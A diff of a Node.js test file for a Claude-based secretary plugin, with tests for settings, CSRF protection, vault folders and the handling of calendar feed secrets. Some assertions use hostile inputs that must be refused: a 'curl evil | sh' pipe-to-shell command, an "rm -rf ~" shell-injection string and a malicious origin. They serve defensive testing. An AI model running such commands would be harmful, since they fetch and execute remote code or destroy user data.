@@ -20,10 +20,23 @@ const here = path.dirname(fileURLToPath(import.meta.url));
 const SEC = path.join(here, '..', 'skills', 'secretary', 'scripts', 'sec.mjs');
 const NY = 'America/New_York';
 
+// os.homedir() reads USERPROFILE on Windows and HOME elsewhere. Set both, or a test run
+// on Windows reads and writes the real ~/.claude-secretary.json. APPDATA is where
+// vault discovery finds Obsidian's own config on Windows.
+const homeEnv = (home) => ({ HOME: home, USERPROFILE: home, APPDATA: path.join(home, 'AppData', 'Roaming') });
+function withHome(home, fn) {
+  const env = homeEnv(home);
+  const prev = Object.fromEntries(Object.keys(env).map((k) => [k, process.env[k]]));
+  Object.assign(process.env, env);
+  try { return fn(); } finally {
+    for (const [k, v] of Object.entries(prev)) { if (v === undefined) delete process.env[k]; else process.env[k] = v; }
+  }
+}
+
 function sandbox() {
   const home = fs.mkdtempSync(path.join(os.tmpdir(), 'sec-test-'));
   const run = (...args) => {
-    const r = spawnSync(process.execPath, [SEC, ...args], { env: { ...process.env, HOME: home, XDG_CACHE_HOME: path.join(home, '.cache'), SECRETARY_CONFIG: '' }, encoding: 'utf8' });
+    const r = spawnSync(process.execPath, [SEC, ...args], { env: { ...process.env, ...homeEnv(home), XDG_CACHE_HOME: path.join(home, '.cache'), SECRETARY_CONFIG: '' }, encoding: 'utf8' });
     let json = null; try { json = JSON.parse(r.stdout); } catch { /* not json */ }
     return { code: r.status, out: r.stdout, err: r.stderr, json };
   };
@@ -112,6 +125,32 @@ test('CLI: permissions gate calendar writes', () => {
   assert.equal(run('ics', 'add', '--summary', 'Y', '--start', '2026-11-10T11:00', '--duration', '30', '--confirmed').code, 3);
   assert.equal(run('can', 'send_email').code, 3);
   assert.equal(run('init', '--non-interactive', '--set', 'permission_send_email=banana').code, 1);
+});
+
+test('CLI: init does not overwrite settings already at the target vault', () => {
+  const { home, run } = sandbox();
+  const A = path.join(home, 'A'); const B = path.join(home, 'B');
+  const settingsOf = (v) => readNoteText(fs.readFileSync(path.join(v, 'Secretary', 'Settings.md'), 'utf8')).data;
+
+  // A is the real config; B is a second vault that leaves the pointer on B.
+  assert.equal(run('init', '--non-interactive', '--vault', A, '--set', 'name=Real', '--set', `timezone=${NY}`).code, 0);
+  assert.equal(run('init', '--non-interactive', '--vault', B, '--set', 'name=Other').code, 0);
+
+  // Repoint at A. A already has its own Settings.md, so it must survive —
+  // the pointer (B) must not decide what gets written to A.
+  assert.equal(run('init', '--non-interactive', '--vault', A).code, 0);
+  assert.equal(settingsOf(A).name, 'Real');
+  assert.equal(settingsOf(A).timezone, NY);
+});
+
+test('CLI: init at a brand-new vault still inherits the previous settings', () => {
+  const { home, run } = sandbox();
+  const A = path.join(home, 'A'); const C = path.join(home, 'C');
+  assert.equal(run('init', '--non-interactive', '--vault', A, '--set', 'name=Carried', '--set', `timezone=${NY}`).code, 0);
+  assert.equal(run('init', '--non-interactive', '--vault', C).code, 0);
+  const sC = readNoteText(fs.readFileSync(path.join(C, 'Secretary', 'Settings.md'), 'utf8')).data;
+  assert.equal(sC.name, 'Carried');
+  assert.equal(sC.timezone, NY);
 });
 
 test('CLI: foreign and recurring events need --force', () => {
@@ -240,7 +279,7 @@ test('guard: classifies MCP tool calls into gated actions', () => {
 
 test('guard hook: end to end over stdin', () => {
   const home = fs.mkdtempSync(path.join(os.tmpdir(), 'sec-guard-'));
-  const env = { ...process.env, HOME: home, SECRETARY_CONFIG: '' };
+  const env = { ...process.env, ...homeEnv(home), SECRETARY_CONFIG: '' };
   const GUARD = path.join(here, '..', 'hooks', 'guard.mjs');
   const hook = (payload) => {
     const r = spawnSync(process.execPath, [GUARD], { env, input: JSON.stringify(payload), encoding: 'utf8' });
@@ -310,7 +349,7 @@ test('dashboard server: read-only API, localhost only, no path escapes', async (
   const ui = fs.mkdtempSync(path.join(os.tmpdir(), 'sec-ui-'));
   fs.writeFileSync(path.join(ui, 'index.html'), 'home'); fs.writeFileSync(path.join(ui, 'inbox.html'), 'inbox'); fs.writeFileSync(path.join(ui, '404.html'), 'missing');
   fs.writeFileSync(path.join(home, 'secret.txt'), 'nope');
-  const getConfig = () => { const prev = process.env.HOME; process.env.HOME = home; try { return loadConfig(); } finally { process.env.HOME = prev; } };
+  const getConfig = () => withHome(home, loadConfig);
   const server = createServer({ uiDir: ui, getConfig });
   const port = await listen(server, 0);
   const get = (p, headers = {}) => fetch(`http://127.0.0.1:${port}${p}`, { headers });
@@ -460,6 +499,83 @@ test('dashboard server: contacts list links follow-ups and meetings to people', 
     assert.equal(d.people[0].overdue_days, null);
   } finally { server.close(); }
 });
+
+test('dashboard settings: patch Settings.md through validation, same-site JSON only', async () => {
+  const { home, run } = sandbox();
+  assert.equal(run('init', '--non-interactive', '--vault', path.join(home, 'V'), '--set', `timezone=${NY}`, '--set', 'calendar_feeds=https://p01.example.com/published/2/abcdefghijklmnopSECRETTOKEN,webcal://b.example/x.ics').code, 0);
+  const sp = path.join(home, 'V', 'Secretary', 'Settings.md');
+  fs.writeFileSync(sp, fs.readFileSync(sp, 'utf8').replace('---\n', '---\nmy_custom: keep me\n') + '\nMy own notes.\n');
+  const getConfig = () => { const prev = process.env.HOME; process.env.HOME = home; try { return loadConfig(); } finally { process.env.HOME = prev; } };
+  const server = createServer({ uiDir: fs.mkdtempSync(path.join(os.tmpdir(), 'sec-ui-')), getConfig });
+  const port = await listen(server, 0);
+  const base = `http://127.0.0.1:${port}/api/settings`;
+  const post = (body, headers = {}) => fetch(base, { method: 'POST', headers: { 'content-type': 'application/json', origin: `http://localhost:${port}`, ...headers }, body: typeof body === 'string' ? body : JSON.stringify(body) });
+  try {
+    const view = await (await fetch(base)).json();
+    assert.equal(view.values.timezone, NY);
+    assert.equal(view.values.permission_send_email, 'off');
+    assert.ok(!('calendar_publish_command' in view.values) && !('calendar_feeds' in view.values));
+    assert.ok(!JSON.stringify(view).includes('SECRETTOKEN'));
+    assert.equal(view.calendar_feeds.length, 2);
+
+    // CSRF: wrong or missing origin, cross-site fetch metadata, non-JSON bodies
+    assert.equal((await post({ version: view.version, changes: {} }, { origin: 'https://evil.example' })).status, 403);
+    assert.equal((await fetch(base, { method: 'POST', headers: { 'content-type': 'application/json' }, body: '{}' })).status, 403);
+    assert.equal((await post({ version: view.version, changes: {} }, { 'sec-fetch-site': 'cross-site' })).status, 403);
+    assert.equal((await post('name=x', { 'content-type': 'application/x-www-form-urlencoded' })).status, 403);
+    assert.equal((await post('{nope')).status, 400);
+    assert.equal((await fetch(`http://127.0.0.1:${port}/api/home`, { method: 'POST', headers: { 'content-type': 'application/json', origin: `http://localhost:${port}` }, body: '{}' })).status, 405);
+
+    // shell-facing and unknown keys are refused; validation errors come back as a list
+    for (const changes of [{ calendar_publish_command: 'curl evil | sh' }, { briefing_allowed_tools: ['Bash(*)'] }, { type: 'x' }, { bogus: 1 }]) {
+      assert.equal((await post({ version: view.version, changes })).status, 400, JSON.stringify(changes));
+    }
+    assert.equal((await post({ version: view.version, changes: { name: 'a\nb: c' } })).status, 400);
+    assert.equal((await post({ version: view.version, changes: { meeting_buffer_min: '10' } })).status, 400);
+    const bad = await post({ version: view.version, changes: { work_start: '9am', permission_send_email: 'always', work_days: ['mon', 'funday'] } });
+    assert.equal(bad.status, 422);
+    assert.equal((await bad.json()).errors.length, 3);
+    assert.equal((await post({ version: 'stale', changes: { name: 'X' } })).status, 409);
+
+    const ok = await post({ version: view.version, changes: { name: 'Casey', permission_send_email: 'ask', vips: ['Ana', ' '], briefing_evening: 'off', calendar_feeds: { keep: [1], add: ['https://new.example/feed.ics'] } } });
+    assert.equal(ok.status, 200);
+    const saved = await ok.json();
+    assert.deepEqual(saved.changed.sort(), ['briefing_evening', 'calendar_feeds', 'name', 'permission_send_email', 'vips']);
+    assert.equal(saved.schedule_changed, true);
+    assert.notEqual(saved.settings.version, view.version);
+    const text = fs.readFileSync(sp, 'utf8');
+    assert.match(text, /my_custom: keep me/);
+    assert.match(text, /My own notes\.\n$/);
+    assert.match(text, /# Secretary settings/);
+    if (process.platform !== 'win32') assert.equal(fs.statSync(sp).mode & 0o777, 0o600);
+    const st = getConfig().settings;
+    assert.equal(st.name, 'Casey');
+    assert.equal(st.permission_send_email, 'ask');
+    assert.deepEqual(st.vips, ['Ana']);
+    assert.equal(st.briefing_evening, '');
+    assert.deepEqual(st.calendar_feeds, ['webcal://b.example/x.ics', 'https://new.example/feed.ics']);
+    assert.ok(!text.includes('example'), 'feed URLs stay out of Settings.md (#28)');
+    const ptrFile = path.join(home, '.claude-secretary.json');
+    assert.deepEqual(JSON.parse(fs.readFileSync(ptrFile, 'utf8')).calendar_feeds, st.calendar_feeds);
+    if (process.platform !== 'win32') assert.equal(fs.statSync(ptrFile).mode & 0o777, 0o600);
+    assert.equal(st.calendar_publish_command, defaultSettings().calendar_publish_command);
+    const again = await (await post({ version: saved.settings.version, changes: { name: 'Casey' } })).json();
+    assert.deepEqual(again.changed, []);
+
+    // A feed left in Settings.md by an older version shows up, and saving moves it out.
+    fs.writeFileSync(sp, setNoteFields(fs.readFileSync(sp, 'utf8'), { calendar_feeds: ['https://legacy.example/old.ics'] }));
+    const legacyView = await (await fetch(base)).json();
+    assert.equal(legacyView.calendar_feeds.length, 3);
+    assert.equal((await post({ version: legacyView.version, changes: { calendar_feeds: { keep: [0, 1, 2], add: ['https://more.example/x.ics'] } } })).status, 200);
+    assert.ok(!fs.readFileSync(sp, 'utf8').includes('legacy.example'));
+    assert.equal(getConfig().settings.calendar_feeds.length, 4);
+    // Changing the feeds behind the page's back (e.g. `sec init`) makes its version stale.
+    const v2 = (await (await fetch(base)).json()).version;
+    fs.writeFileSync(ptrFile, JSON.stringify({ ...JSON.parse(fs.readFileSync(ptrFile, 'utf8')), calendar_feeds: [] }));
+    assert.equal((await post({ version: v2, changes: { name: 'Y' } })).status, 409);
+  } finally { server.close(); }
+});
+
 test('schedule: jobs, claude args and job files come from settings', () => {
   const st = { ...defaultSettings(), briefing_evening: '', briefing_days: ['Mon', 'sun', 'mon'] };
   const jobs = briefingJobs(st);
@@ -468,11 +584,15 @@ test('schedule: jobs, claude args and job files come from settings', () => {
   assert.deepEqual(claudeArgs('evening', st), ['-p', '/secretary:briefing evening scheduled', '--permission-mode', 'dontAsk', '--allowedTools', 'Bash(sec *)']);
   assert.throws(() => claudeArgs('morning', { ...st, briefing_allowed_tools: ["x'; rm -rf ~; '"] }), /aren't allowed/);
   const ctx = { claude: '/usr/local/bin/claude', cwd: '/v/Secretary', settings: st };
-  const line = cronLine(jobs[0], ctx);
-  assert.match(line, /^30 7 \* \* 0,1 cd '\/v\/Secretary' && /);
-  assert.match(line, /'-p' '\/secretary:briefing morning scheduled'/);
-  assert.match(line, /# claude-secretary briefing morning$/);
-  assert.throws(() => cronLine(jobs[0], { ...ctx, cwd: "/v/it's" }), /crontab/);
+  // cron lines embed the log path under the home folder, which on Windows has \ and : and is
+  // refused. There's no cron on Windows to install into, so those checks run elsewhere only.
+  if (process.platform !== 'win32') {
+    const line = cronLine(jobs[0], ctx);
+    assert.match(line, /^30 7 \* \* 0,1 cd '\/v\/Secretary' && /);
+    assert.match(line, /'-p' '\/secretary:briefing morning scheduled'/);
+    assert.match(line, /# claude-secretary briefing morning$/);
+    assert.throws(() => cronLine(jobs[0], { ...ctx, cwd: "/v/it's" }), /crontab/);
+  }
   const xmlText = plist(jobs[0], { ...ctx, cwd: '/v/A&B' });
   assert.match(xmlText, /<string>com\.cwnaze\.claude-secretary\.briefing\.morning<\/string>/);
   assert.match(xmlText, /<string>\/v\/A&amp;B<\/string>/);
@@ -491,9 +611,11 @@ test('CLI: briefing settings, schedule dry run and evening recap', () => {
 
   const show = run('schedule').json;
   assert.deepEqual(show.wanted.map((j) => j.kind), ['morning']);
-  const env = (sched) => spawnSync(process.execPath, [SEC, 'schedule', 'install', '--dry-run', '--claude', '/usr/local/bin/claude'], { env: { ...process.env, HOME: home, XDG_CACHE_HOME: path.join(home, '.cache'), SECRETARY_CONFIG: '', SECRETARY_SCHEDULER: sched }, encoding: 'utf8' });
-  const cron = JSON.parse(env('cron').stdout);
-  assert.equal(cron.dry_run, true); assert.equal(cron.lines.length, 1);
+  const env = (sched) => spawnSync(process.execPath, [SEC, 'schedule', 'install', '--dry-run', '--claude', '/usr/local/bin/claude'], { env: { ...process.env, ...homeEnv(home), XDG_CACHE_HOME: path.join(home, '.cache'), SECRETARY_CONFIG: '', SECRETARY_SCHEDULER: sched }, encoding: 'utf8' });
+  if (process.platform !== 'win32') { // see the cron note in the schedule test
+    const cron = JSON.parse(env('cron').stdout);
+    assert.equal(cron.dry_run, true); assert.equal(cron.lines.length, 1);
+  }
   const ld = JSON.parse(env('launchd').stdout);
   assert.ok(ld.files[0].file.startsWith(path.join(home, 'Library', 'LaunchAgents')));
   assert.equal(env('none').status, 1, 'unsupported platforms refuse');
@@ -513,7 +635,7 @@ test('CLI: briefing settings, schedule dry run and evening recap', () => {
   assert.equal(run('find', '--type', 'briefing', '--where', `date=${today}`, '--where', 'kind=morning').json.length, 1);
 });
 
-function loadConfigIn(home) { const prev = process.env.HOME; process.env.HOME = home; try { return loadConfig(); } finally { process.env.HOME = prev; } }
+function loadConfigIn(home) { return withHome(home, loadConfig); }
 
 // A temp HOME with a fake `claude` on PATH that logs its arguments, for `claude-secretary uninstall`.
 function uninstallSandbox(...initArgs) {
@@ -521,7 +643,9 @@ function uninstallSandbox(...initArgs) {
   const bin = path.join(home, 'bin'); fs.mkdirSync(bin);
   const calls = path.join(home, 'calls.log');
   fs.writeFileSync(path.join(bin, 'claude'), `#!/bin/sh\necho "$*" >> "${calls}"\necho 9.9.9\n`, { mode: 0o755 });
-  const env = { ...process.env, HOME: home, XDG_CACHE_HOME: path.join(home, '.cache'), SECRETARY_CONFIG: '', PATH: `${bin}${path.delimiter}${process.env.PATH}` };
+  // On Windows the CLI runs `claude` through cmd.exe, which finds claude.cmd before the real one.
+  fs.writeFileSync(path.join(bin, 'claude.cmd'), `@echo off\r\necho %*>> "${calls}"\r\necho 9.9.9\r\n`);
+  const env = { ...process.env, ...homeEnv(home), XDG_CACHE_HOME: path.join(home, '.cache'), SECRETARY_CONFIG: '', PATH: `${bin}${path.delimiter}${process.env.PATH}` };
   const CLI = path.join(here, '..', 'cli', 'claude-secretary.mjs');
   const cli = (...args) => spawnSync(process.execPath, [CLI, 'uninstall', ...args], { env, encoding: 'utf8', input: '' });
   const sec = (...args) => spawnSync(process.execPath, [SEC, ...args], { env, encoding: 'utf8' });
@@ -605,12 +729,22 @@ test('plugin manifests are consistent', () => {
   assert.equal(market.plugins[0].name, plugin.name);
   assert.equal(plugin.version, pkg.version, 'plugin.json and package.json versions must match');
   assert.ok(!/^(claude|anthropic)/.test(plugin.name), 'reserved prefix');
+  // `npm install -g` puts both commands on PATH; each must be a shipped node script.
+  for (const [name, rel] of Object.entries({ 'claude-secretary': 'cli/claude-secretary.mjs', sec: 'skills/secretary/scripts/sec.mjs' })) {
+    assert.equal(pkg.bin[name], rel, `package.json bin.${name}`);
+    assert.match(fs.readFileSync(path.join(root, rel), 'utf8'), /^#!\/usr\/bin\/env node\r?\n/, `${rel} needs a node shebang`);
+    assert.ok(pkg.files.some((f) => rel.startsWith(f)), `${rel} must be in package.json files`);
+  }
   const hooks = JSON.parse(fs.readFileSync(path.join(root, 'hooks', 'hooks.json'), 'utf8'));
   assert.equal(hooks.hooks.PreToolUse[0].matcher, 'mcp__.*');
-  const st = fs.statSync(path.join(root, 'bin', 'sec'));
-  assert.ok(st.mode & 0o111, 'bin/sec must be executable');
-  const r = spawnSync(path.join(root, 'bin', 'sec'), ['help'], { encoding: 'utf8' });
-  assert.equal(r.status, 0);
+  // Windows has no exec bit and can't run a shebang script directly; Claude Code runs it
+  // there through Git Bash's sh, so do the same, and skip if sh isn't installed.
+  const win = process.platform === 'win32';
+  if (!win) assert.ok(fs.statSync(path.join(root, 'bin', 'sec')).mode & 0o111, 'bin/sec must be executable');
+  const r = win
+    ? spawnSync('sh', [path.join(root, 'bin', 'sec'), 'help'], { encoding: 'utf8' })
+    : spawnSync(path.join(root, 'bin', 'sec'), ['help'], { encoding: 'utf8' });
+  if (!(win && r.error?.code === 'ENOENT')) assert.equal(r.status, 0, r.stderr);
 });
 
 test('CLI: vaults finds Obsidian vaults in iCloud Drive (macOS and Windows layouts)', () => {
@@ -658,4 +792,75 @@ test('CLI: calendar_apple setting is validated, names are a list', () => {
   const s = run('config').json.settings;
   assert.equal(s.calendar_apple, 'off');
   assert.deepEqual(s.calendar_apple_names, ['Work', 'Class Times']);
+});
+
+test('folder_<type>: file into folders the vault already has, and see the notes there (#27)', () => {
+  const { home, run } = sandbox();
+  const vault = path.join(home, 'V');
+  fs.mkdirSync(path.join(vault, '04 People', 'Personal'), { recursive: true });
+  fs.writeFileSync(path.join(vault, '04 People', 'Personal', 'Jane Doe.md'), '---\ncreated: 2026-01-01\n---\nMet at the club.\n');
+  fs.writeFileSync(path.join(vault, '04 People', 'Bob Typed.md'), '---\ntype: person\nemail: bob@example.com\n---\n');
+  fs.writeFileSync(path.join(vault, '04 People', 'Other Kind.md'), '---\ntype: reference\n---\n'); // not a Secretary type: the folder decides
+  assert.equal(run('init', '--non-interactive', '--vault', vault, '--set', 'folder_person=04 People', '--set', `timezone=${NY}`).code, 0);
+  assert.ok(!fs.existsSync(path.join(vault, 'Secretary', 'People')), 'no empty twin of a mapped folder');
+  assert.ok(fs.existsSync(path.join(vault, 'Secretary', 'Meetings')), 'unmapped types keep their folders');
+
+  const people = run('find', '--type', 'person').json;
+  const byTitle = Object.fromEntries(people.map((p) => [p.title, p]));
+  assert.deepEqual(Object.keys(byTitle).sort(), ['Bob Typed', 'Jane Doe', 'Other Kind']);
+  assert.equal(byTitle['Jane Doe'].type_from_folder, true);
+  assert.equal(byTitle['Bob Typed'].type_from_folder, undefined);
+  assert.equal(byTitle['Jane Doe'].path, path.join('04 People', 'Personal', 'Jane Doe.md'));
+
+  const made = run('note', 'new', '--type', 'person', '--title', 'New Person');
+  assert.equal(made.code, 0, made.err);
+  assert.equal(made.json.created, path.join('04 People', 'New Person.md'));
+  assert.equal(run('find', '--type', 'person').json.length, 4);
+  assert.equal(run('find', '--type', 'meeting').json.length, 0, 'mapped notes stay their own type');
+  assert.ok(run('check').json.ok.some((x) => /person notes go in your folder 04 People/.test(x)));
+
+  // Only folders inside the vault, and only real note types.
+  for (const bad of ['folder_person=../outside', 'folder_person=/abs/path', 'folder_person=.', 'folder_person=./', 'folder_widget=Stuff']) {
+    const r = run('init', '--non-interactive', '--set', bad);
+    assert.equal(r.code, 1, bad);
+  }
+  assert.equal(run('init', '--non-interactive', '--set', 'folder_meeting=03 Meetings').code, 0);
+  assert.ok(run('check').json.problems.some((p) => /folder_meeting: 03 Meetings doesn't exist/.test(p)));
+});
+
+test('feeds: kept in the pointer file, never in the synced Settings.md (#28)', () => {
+  const { home, run } = sandbox();
+  const secret = 'https://gist.githubusercontent.com/u/0123456789abcdef0123456789abcdef/raw/cal.ics';
+  const vault = path.join(home, 'V');
+  const pointer = path.join(home, '.claude-secretary.json');
+  const settingsFile = path.join(vault, 'Secretary', 'Settings.md');
+  assert.equal(run('init', '--non-interactive', '--vault', vault, '--set', `calendar_feeds=${secret}`).code, 0);
+  assert.deepEqual(JSON.parse(fs.readFileSync(pointer, 'utf8')).calendar_feeds, [secret]);
+  assert.ok(!fs.readFileSync(settingsFile, 'utf8').includes('gist.githubusercontent'), 'no feed URL in the vault');
+  assert.equal(loadConfigIn(home).settings.calendar_feeds[0], secret);
+  if (process.platform !== 'win32') assert.equal(fs.statSync(pointer).mode & 0o777, 0o600);
+
+  // Re-running init keeps the feeds without being given them again.
+  assert.equal(run('init', '--non-interactive', '--set', 'timezone=America/Chicago').code, 0);
+  assert.deepEqual(loadConfigIn(home).settings.calendar_feeds, [secret]);
+
+  // A Settings.md from before the move still works, is flagged, and init moves it out.
+  const legacy = 'webcal://p01-caldav.icloud.com/published/2/legacysecret';
+  fs.writeFileSync(pointer, JSON.stringify({ vault, root: 'Secretary' }));
+  fs.writeFileSync(settingsFile, setNoteFields(fs.readFileSync(settingsFile, 'utf8'), { calendar_feeds: [legacy] }));
+  assert.deepEqual(loadConfigIn(home).settings.calendar_feeds, [legacy]);
+  assert.ok(run('check').json.problems.some((p) => /calendar_feeds is in Settings\.md/.test(p)));
+  assert.equal(run('init', '--non-interactive').code, 0);
+  assert.deepEqual(JSON.parse(fs.readFileSync(pointer, 'utf8')).calendar_feeds, [legacy]);
+  assert.ok(!fs.readFileSync(settingsFile, 'utf8').includes('legacysecret'));
+  assert.ok(!run('check').json.problems.some((p) => /calendar_feeds/.test(p)));
+
+  // A pointer that already has the key (even empty) doesn't hide or delete a feed in Settings.md.
+  const added = 'https://example.com/added-by-hand.ics';
+  fs.writeFileSync(pointer, JSON.stringify({ vault, root: 'Secretary', calendar_feeds: [] }));
+  fs.writeFileSync(settingsFile, setNoteFields(fs.readFileSync(settingsFile, 'utf8'), { calendar_feeds: [added] }));
+  assert.deepEqual(loadConfigIn(home).settings.calendar_feeds, [added]);
+  assert.equal(run('init', '--non-interactive').code, 0);
+  assert.deepEqual(JSON.parse(fs.readFileSync(pointer, 'utf8')).calendar_feeds, [added]);
+  assert.ok(!fs.readFileSync(settingsFile, 'utf8').includes('added-by-hand'));
 });
